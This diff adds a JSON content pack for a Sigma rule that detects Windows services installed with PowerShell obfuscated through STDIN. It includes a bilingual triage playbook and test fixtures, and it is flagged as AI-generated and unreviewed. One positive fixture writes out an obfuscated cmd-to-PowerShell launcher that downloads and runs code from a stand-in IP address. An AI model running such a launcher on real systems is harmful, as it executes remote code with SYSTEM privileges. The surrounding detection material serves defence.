@@ -1,0 +1,138 @@
+{
+  "rule": {
+    "id": "72862bf2-0eb1-11eb-adc1-0242ac120002",
+    "title": "Invoke-Obfuscation STDIN+ Launcher - System",
+    "level": "high",
+    "status": "test",
+    "author": "Jonathan Cheong, oscd.community",
+    "path": "windows/builtin/system/service_control_manager/win_system_invoke_obfuscation_stdin_services.yml",
+    "url": "https://github.com/SigmaHQ/sigma/blob/05d1031f537e830b76da53bae2400c5814c89165/rules/windows/builtin/system/service_control_manager/win_system_invoke_obfuscation_stdin_services.yml",
+    "license": "DRL-1.1",
+    "techniques": [
+      "T1027",
+      "T1059.001"
+    ],
+    "folder": "rules"
+  },
+  "playbook": {
+    "es": {
+      "summary": "Se instaló un servicio de Windows (evento 7045) cuyo ImagePath usa cmd /c o /r para pasar un comando a PowerShell por STDIN, un patrón típico de Invoke-Obfuscation. Es probable que se trate de ejecución maliciosa o de movimiento lateral.",
+      "what_it_detects": "Eventos 7045 del Service Control Manager donde ImagePath contiene 'cmd', 'powershell' y '/c' o '/r', además de 'noexit' o de 'input' junto con '$' (por ejemplo, $input o ${input}).",
+      "why_it_matters": "Los atacantes crean servicios para ejecutar PowerShell como SYSTEM, a menudo de forma remota (estilo PsExec). La ofuscación por STDIN oculta el comando real a controles simples (T1027, T1059.001).",
+      "triage_steps": [
+        "Revise el ImagePath completo: identifique el texto enviado con echo hacia PowerShell, URLs, DownloadString, cadenas codificadas y mayúsculas y minúsculas mezcladas.",
+        "Anote ServiceName, ServiceType, StartType y AccountName; los nombres aleatorios o sin sentido son sospechosos.",
+        "Determine quién instaló el servicio: busque inicios de sesión de tipo 3 (4624) y accesos a ADMIN$ o IPC$ (5140/5145) en el host dentro de +/- 15 minutos.",
+        "Correlacione el telemetry del endpoint (Sysmon 1, EDR) en busca de procesos hijos de services.exe, cmd.exe y powershell.exe, y de conexiones salientes.",
+        "Revise los registros de PowerShell (4103/4104) para recuperar el script desofuscado.",
+        "Compruebe si la misma cuenta o IP de origen generó alertas o instalaciones de servicios similares en otros hosts."
+      ],
+      "false_positives": [
+        "La regla no documenta falsos positivos conocidos.",
+        "Herramientas de administración o despliegue que crean servicios temporales con cmd y PowerShell, si coincidieran con 'noexit' o '$input'.",
+        "Ejercicios de red team o pruebas de detección autorizadas."
+      ],
+      "response_steps": [
+        "Valide con el dueño del sistema si la instalación estaba autorizada; si no, escale el caso como incidente.",
+        "Aísle el host y deshabilite la cuenta usada para crear el servicio si hay indicios de compromiso.",
+        "Detenga y elimine el servicio malicioso después de preservar la evidencia (registro, eventos y memoria).",
+        "Bloquee las URLs y los dominios identificados y búsquelos en todo el entorno.",
+        "Restablezca las credenciales expuestas y revise si hay persistencia adicional antes de reintegrar el host."
+      ],
+      "severity_rationale": "Es alta porque un servicio con PowerShell ofuscado ejecuta código como SYSTEM y casi nunca es legítimo."
+    },
+    "en": {
+      "summary": "A Windows service was installed (event 7045) with an ImagePath that uses cmd /c or /r to send a command to PowerShell through STDIN, a typical Invoke-Obfuscation pattern. This most likely indicates malicious execution or lateral movement.",
+      "what_it_detects": "Service Control Manager 7045 events where ImagePath contains 'cmd', 'powershell' and '/c' or '/r', plus either 'noexit' or both 'input' and '$' (for example $input or ${input}).",
+      "why_it_matters": "Attackers create services to run PowerShell as SYSTEM, often remotely (PsExec-style). STDIN obfuscation hides the real command from simple controls (T1027, T1059.001).",
+      "triage_steps": [
+        "Read the full ImagePath: identify the text echoed into PowerShell, URLs, DownloadString, encoded strings and mixed letter case.",
+        "Record ServiceName, ServiceType, StartType and AccountName; random or meaningless names are suspicious.",
+        "Find who installed the service: look for type 3 logons (4624) and ADMIN$ or IPC$ access (5140/5145) on the host within +/- 15 minutes.",
+        "Correlate endpoint telemetry (Sysmon 1, EDR) for child processes of services.exe, cmd.exe and powershell.exe, and for outbound connections.",
+        "Check PowerShell logs (4103/4104) to recover the deobfuscated script.",
+        "Check whether the same account or source IP triggered alerts or similar service installs on other hosts."
+      ],
+      "false_positives": [
+        "The rule lists no known false positives.",
+        "Admin or deployment tools that create temporary services with cmd and PowerShell, if they happen to use 'noexit' or '$input'.",
+        "Authorized red team exercises or detection tests."
+      ],
+      "response_steps": [
+        "Confirm with the system owner whether the install was authorized; if not, escalate as an incident.",
+        "Isolate the host and disable the account that created the service if there are signs of compromise.",
+        "Stop and delete the malicious service after preserving evidence (registry, event logs, memory).",
+        "Block the identified URLs and domains, and search for them across the environment.",
+        "Reset exposed credentials and look for additional persistence before returning the host to service."
+      ],
+      "severity_rationale": "High is appropriate because a service running obfuscated PowerShell executes code as SYSTEM and is rarely legitimate."
+    }
+  },
+  "fixtures": {
+    "positive": [
+      {
+        "description": "A service installed with cmd /C echoing a command into PowerShell -NoExit through STDIN",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Channel": "System",
+          "Computer": "WS-0142.andes.example.com",
+          "ServiceName": "xKqTzPa",
+          "ImagePath": "c:\\windows\\sYstEm32\\CmD.eXE /C\"echO\\Invoke-Expression (New-Object Net.WebClient).DownloadString('http://203.0.113.10/a') | POwersHELl -NoEXiT -\"",
+          "ServiceType": "user mode service",
+          "StartType": "demand start",
+          "AccountName": "LocalSystem"
+        }
+      },
+      {
+        "description": "A service ImagePath that uses cmd /c and the PowerShell $InpUt automatic variable via InvokeScript",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Channel": "System",
+          "Computer": "SRV-FILE02.andes.example.com",
+          "ServiceName": "mVbRwq",
+          "ImagePath": "c:\\WiNDOws\\sysTEm32\\cmd.EXe /C \" ECHo Write-Output test | POwersHELl -nol ${EXEcUtIONCONTeXT}.INvOkEComMANd.InvOKEScRIPt( $InpUt )\"",
+          "ServiceType": "user mode service",
+          "StartType": "demand start",
+          "AccountName": "LocalSystem"
+        }
+      }
+    ],
+    "negative": [
+      {
+        "description": "A legitimate maintenance service that runs a PowerShell script file through cmd /c, with no noexit and no $input",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Channel": "System",
+          "Computer": "SRV-APP01.andes.example.com",
+          "ServiceName": "BackupTask",
+          "ImagePath": "C:\\Windows\\System32\\cmd.exe /c powershell.exe -ExecutionPolicy Bypass -File C:\\Scripts\\backup.ps1",
+          "ServiceType": "user mode service",
+          "StartType": "auto start",
+          "AccountName": "LocalSystem"
+        }
+      },
+      {
+        "description": "The same obfuscated string in a 7036 service state change event, which is not a 7045 install event",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7036,
+          "Channel": "System",
+          "Computer": "WS-0142.andes.example.com",
+          "ImagePath": "c:\\windows\\system32\\cmd.exe /c echo x | powershell -NoExit -",
+          "param1": "xKqTzPa",
+          "param2": "running"
+        }
+      }
+    ]
+  },
+  "generated": {
+    "tool": "content-pack/1",
+    "model": "claude-opus-5-5",
+    "at": "2026-12-02T19:01:10+00:00",
+    "review": "unreviewed",
+    "notice": "AI-generated content. Review it before relying on it. Fixtures are validated by Centinela's engine in session S7."
+  }
+}
